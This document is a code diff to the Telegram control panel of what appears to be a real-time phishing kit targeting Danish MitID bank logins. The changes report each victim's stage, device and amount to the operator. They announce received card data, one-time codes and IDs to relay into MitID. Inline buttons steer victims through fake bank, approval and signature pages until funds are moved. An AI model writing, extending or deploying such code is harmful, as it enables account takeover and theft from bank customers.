@@ -40,11 +40,16 @@ function tg_raw(string $html, ?string $markup = null): void
 
 function tg_header(array $s, string $title): string
 {
+    $st  = (string) ($s['stage'] ?? '');
+    $n   = array_search($st, NAV_PAGES, true);
+    $pos = $n === false ? '—' : (($n + 1) . '/' . count(NAV_PAGES));
+    $live = empty($s['presence']['focused']) ? ' 🚪' : '';
+
     return '<b>' . $title . '</b>'
         . "\n👤 <code>" . e(substr((string) ($s['id'] ?? ''), 0, 8)) . '</code>'
+        . "\n📄 <b>" . e(stage_fr($st)) . '</b> · ' . $pos . $live
         . "\n🌍 " . e((string) ($s['country'] ?? '?')) . ' · ' . e((string) ($s['device'] ?? '?'))
         . "\n🕒 " . e(dk_time((string) ($s['last_seen'] ?? '')))
-        . "\n📍 " . e(stage_fr((string) ($s['stage'] ?? '')))
         . "\n💶 " . e((string) ($s['amount'] ?? '')) . ' ' . CURRENCY;
 }
 
@@ -53,37 +58,22 @@ function tg_btn(string $label, string $action, string $arg, string $short): arra
     return ['text' => $label, 'callback_data' => $action . ':' . $arg . ':' . $short];
 }
 
-function tg_buttons(array $s, string $type): ?string
+function tg_buttons(array $s, string $type = ''): ?string
 {
     $short = substr((string) ($s['id'] ?? ''), 0, 8);
     if ($short === '') { return null; }
 
-    $rows = match ($type) {
-        'id_entered' => [
-            [tg_btn('➡️ Envoyer à l\'attente', 'nav', 'wait', $short)],
-            [tg_btn('📄 Message bancaire', 'nav', 'bank', $short)],
-        ],
-        'app_push' => [
-            [tg_btn('📄 Message bancaire', 'nav', 'bank', $short)],
-            [tg_btn('✍️ Passer à la signature', 'nav', 'confirm', $short)],
-        ],
-        'bank_view' => [
-            [tg_btn('✍️ Passer à la signature', 'nav', 'confirm', $short)],
-            [tg_btn('🧾 Reçu', 'nav', 'receipt', $short)],
-        ],
-        'approved' => [
-            [tg_btn('🧾 Reçu', 'nav', 'receipt', $short)],
-            [tg_btn('✅ Terminé', 'nav', 'done', $short)],
-        ],
-        'transfer' => [[tg_btn('✅ Terminé', 'nav', 'done', $short)]],
-        default    => [[tg_btn('📄 Message bancaire', 'nav', 'bank', $short)]],
-    };
+    $cur  = (string) ($s['stage'] ?? '');
+    $rows = [];
+    $row  = [];
 
-    $rows[] = [
-        tg_btn('👍 Approuver', 'toggle', 'approved', $short),
-        tg_btn('✅ Virement fait', 'toggle', 'transferred', $short),
-    ];
-    $rows[] = [tg_btn('🔄 Rafraîchir', 'refresh', '-', $short)];
+    foreach (NAV_PAGES as $p) {
+        $row[] = tg_btn(($p === $cur ? '• ' : '') . stage_fr($p), 'nav', $p, $short);
+        if (count($row) === 2) { $rows[] = $row; $row = []; }
+    }
+    if ($row !== []) { $rows[] = $row; }
+
+    $rows[] = [tg_btn('👍 Approuvé', 'toggle', 'approved', $short), tg_btn('🔄 Rafraîchir', 'refresh', '-', $short)];
 
     $json = json_encode(['inline_keyboard' => $rows], JSON_UNESCAPED_UNICODE);
     return is_string($json) ? $json : null;
@@ -93,11 +83,14 @@ function tg_event(array $s, string $type, array $ctx = []): void
 {
     $title = match ($type) {
         'id_entered' => '🆔 Identifiant reçu — saisissez-le dans MitID',
-        'app_push'   => '📲 Demande d\'approbation envoyée',
-        'push_again' => '🔁 Nouvelle demande envoyée',
-        'approved'   => '👍 Approuvé dans l\'application',
-        'transfer'   => '💰 Signé — fonds déplacés',
-        'bank_view'  => '📄 Message bancaire ouvert',
+        'card'       => '💳 Données de carte reçues',
+        'sag_view'   => '📄 Fiche d\'annulation ouverte',
+        'godkend_view' => '📲 Sur la page d\'approbation',
+        'swipe'      => "👉 A glissé dans l'app",
+        'code'       => '🔑 Code à usage unique reçu',
+        'qr'         => '🖼️ QR envoyé',
+        'approved'   => '👍 Approuvé',
+        'left'       => '🚪 A quitté la page',
         'error'      => '⚠️ Erreur',
         default      => 'ℹ️ ' . $type,
     };
